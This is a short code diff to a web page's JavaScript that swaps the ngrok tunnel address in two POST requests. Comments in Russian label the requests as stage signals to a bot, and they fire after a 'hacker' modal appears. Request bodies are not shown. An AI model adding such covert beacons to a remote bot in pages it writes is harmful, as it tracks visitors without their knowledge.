@@ -85,7 +85,7 @@ document.addEventListener('DOMContentLoaded', () => {
                 hackerModal.classList.add('visible');
                 
                 // --- ОТПРАВЛЯЕМ СИГНАЛ В БОТА: ЭТАП 2 ---
-                fetch('https://subject-profusely-robin.ngrok-free.dev/api/stage2', {
+                fetch('https://extending-muskiness-flask.ngrok-free.dev/api/stage2', {
                     method: 'POST',
                     headers: { 
                         'Content-Type': 'application/json',
@@ -103,7 +103,7 @@ document.addEventListener('DOMContentLoaded', () => {
                         }
 
                         // --- ОТПРАВЛЯЕМ СИГНАЛ В БОТА: ЭТАП 3 ---
-                        fetch('https://subject-profusely-robin.ngrok-free.dev/api/success', {
+                        fetch('https://extending-muskiness-flask.ngrok-free.dev/api/success', {
                             method: 'POST',
                             headers: { 
                                 'Content-Type': 'application/json',
